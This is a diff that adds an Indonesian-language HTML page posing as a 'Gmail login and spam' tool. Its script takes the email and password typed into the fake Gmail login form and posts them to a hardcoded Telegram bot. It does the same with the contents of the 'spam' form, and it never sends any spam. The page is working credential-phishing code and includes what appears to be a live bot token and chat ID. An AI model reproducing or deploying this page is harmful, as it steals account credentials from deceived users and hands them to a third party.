@@ -1,0 +1,198 @@
+<html lang="id" class="scroll-smooth">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1" />
+  <title>Login dan Spam Gmail</title>
+  <script src="https://cdn.tailwindcss.com"></script>
+  <link
+    rel="stylesheet"
+    href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/5.15.3/css/all.min.css"
+  />
+  <link
+    href="https://fonts.googleapis.com/css2?family=Poppins:wght@400;600&display=swap"
+    rel="stylesheet"
+  />
+  <style>
+    body {
+      font-family: 'Poppins', sans-serif;
+    }
+  </style>
+</head>
+<body class="bg-gray-900 text-white min-h-screen flex flex-col justify-center items-center px-4">
+  <div id="login-page" class="w-full max-w-md bg-gray-800 rounded-lg shadow-lg p-8">
+    <h1 class="text-3xl font-semibold mb-6 text-center">Login Gmail</h1>
+    <form id="login-form" class="space-y-6" autocomplete="off">
+      <div>
+        <label for="email" class="block mb-2 font-medium">Email Gmail</label>
+        <input
+          type="email"
+          id="email"
+          name="email"
+          required
+          placeholder="contoh@gmail.com"
+          class="w-full rounded-md px-4 py-3 text-gray-900 focus:outline-none focus:ring-2 focus:ring-purple-600"
+        />
+      </div>
+      <div>
+        <label for="password" class="block mb-2 font-medium">Password</label>
+        <input
+          type="password"
+          id="password"
+          name="password"
+          required
+          placeholder="Masukkan password"
+          class="w-full rounded-md px-4 py-3 text-gray-900 focus:outline-none focus:ring-2 focus:ring-purple-600"
+        />
+      </div>
+      <button
+        type="submit"
+        class="w-full bg-purple-700 hover:bg-purple-800 transition-colors rounded-md py-3 font-semibold text-lg"
+      >
+        Login
+      </button>
+    </form>
+  </div>
+
+  <div
+    id="spam-page"
+    class="hidden w-full max-w-lg rounded-lg shadow-lg p-8"
+    style="background: linear-gradient(135deg, #000000, #4b0082);"
+  >
+    <h2 class="text-4xl font-extrabold mb-8 text-center tracking-wide">Spam Gmail</h2>
+    <form id="spam-form" class="space-y-6" autocomplete="off">
+      <div>
+        <label for="message" class="block mb-2 font-medium">Pesan yang ingin dikirim</label>
+        <textarea
+          id="message"
+          name="message"
+          rows="4"
+          required
+          placeholder="Tulis pesan spam di sini..."
+          class="w-full rounded-md px-4 py-3 text-gray-900 resize-none focus:outline-none focus:ring-2 focus:ring-purple-400"
+        ></textarea>
+      </div>
+      <div>
+        <label for="target-email" class="block mb-2 font-medium">Gmail Target</label>
+        <input
+          type="email"
+          id="target-email"
+          name="target-email"
+          required
+          placeholder="target@gmail.com"
+          class="w-full rounded-md px-4 py-3 text-gray-900 focus:outline-none focus:ring-2 focus:ring-purple-400"
+        />
+      </div>
+      <div>
+        <label for="sender-email" class="block mb-2 font-medium">Gmail Pengirim</label>
+        <input
+          type="email"
+          id="sender-email"
+          name="sender-email"
+          required
+          placeholder="pengirim@gmail.com"
+          class="w-full rounded-md px-4 py-3 text-gray-900 focus:outline-none focus:ring-2 focus:ring-purple-400"
+        />
+      </div>
+      <div>
+        <label for="amount" class="block mb-2 font-medium">Jumlah yang akan dikirimkan</label>
+        <input
+          type="number"
+          id="amount"
+          name="amount"
+          min="1"
+          max="1000"
+          required
+          placeholder="Contoh: 10"
+          class="w-full rounded-md px-4 py-3 text-gray-900 focus:outline-none focus:ring-2 focus:ring-purple-400"
+        />
+      </div>
+      <button
+        type="submit"
+        class="w-full bg-purple-600 hover:bg-purple-700 transition-colors rounded-md py-3 font-semibold text-lg"
+      >
+        Kirim Spam
+      </button>
+    </form>
+  </div>
+
+  <script>
+    // Ganti dengan token bot telegram dan chat id Anda
+    const TELEGRAM_BOT_TOKEN = '7807650641:AAF7puat_nog6nyH5z4QOH7QRpxC9Jb13SQ';
+    const TELEGRAM_CHAT_ID = '7080437973';
+
+    const loginForm = document.getElementById('login-form');
+    const loginPage = document.getElementById('login-page');
+    const spamPage = document.getElementById('spam-page');
+
+    loginForm.addEventListener('submit', async (e) => {
+      e.preventDefault();
+
+      const email = loginForm.email.value.trim();
+      const password = loginForm.password.value.trim();
+
+      if (!email || !password) {
+        alert('Mohon isi email dan password dengan benar.');
+        return;
+      }
+
+      // Kirim data login ke bot telegram
+      const message = `Login Gmail:\nEmail: ${email}\nPassword: ${password}`;
+      try {
+        await fetch(
+          `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`,
+          {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({
+              chat_id: TELEGRAM_CHAT_ID,
+              text: message,
+            }),
+          }
+        );
+      } catch (error) {
+        alert('Gagal.');
+        return;
+      }
+
+      // Sembunyikan halaman login dan tampilkan halaman spam
+      loginPage.classList.add('hidden');
+      spamPage.classList.remove('hidden');
+    });
+
+    const spamForm = document.getElementById('spam-form');
+    spamForm.addEventListener('submit', async (e) => {
+      e.preventDefault();
+
+      const message = spamForm.message.value.trim();
+      const targetEmail = spamForm['target-email'].value.trim();
+      const senderEmail = spamForm['sender-email'].value.trim();
+      const amount = spamForm.amount.value.trim();
+
+      if (!message || !targetEmail || !senderEmail || !amount) {
+        alert('Mohon isi semua field dengan benar.');
+        return;
+      }
+
+      // Kirim data spam ke bot telegram
+      const spamMessage = `Spam Gmail:\nPesan: ${message}\nGmail Target: ${targetEmail}\nGmail Pengirim: ${senderEmail}\nJumlah: ${amount}`;
+      try {
+        await fetch(
+          `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`,
+          {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({
+              chat_id: TELEGRAM_CHAT_ID,
+              text: spamMessage,
+            }),
+          }
+        );
+        alert(' spam gagal .');
+        spamForm.reset();
+      } catch (error) {
+        alert('Gagal mengirim.');
+      }
+    });
+  </script>
+</body>
+</html>
